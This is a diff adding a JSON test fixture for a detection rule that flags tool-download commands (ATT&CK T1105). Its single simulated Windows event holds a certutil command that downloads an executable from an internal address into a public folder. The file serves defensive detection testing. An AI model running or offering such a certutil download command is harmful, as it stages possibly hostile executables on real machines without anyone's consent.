@@ -1,0 +1,25 @@
+{
+  "rule_id": "SIGMA_DOWNLOAD_CMD_01",
+  "expect": {
+    "rule_id": "SIGMA_DOWNLOAD_CMD_01",
+    "count": 1,
+    "severity": "HIGH",
+    "techniques": [
+      "T1105"
+    ]
+  },
+  "events": [
+    {
+      "kind": "windows",
+      "t": 0,
+      "event_id": 4688,
+      "data": {
+        "SubjectUserName": "j.doe",
+        "NewProcessId": "0x1f4c",
+        "NewProcessName": "C:\\Windows\\System32\\certutil.exe",
+        "CommandLine": "certutil.exe -urlcache -split -f http://10.0.0.5/a.exe C:\\Users\\Public\\a.exe",
+        "ParentProcessName": "C:\\Windows\\explorer.exe"
+      }
+    }
+  ]
+}
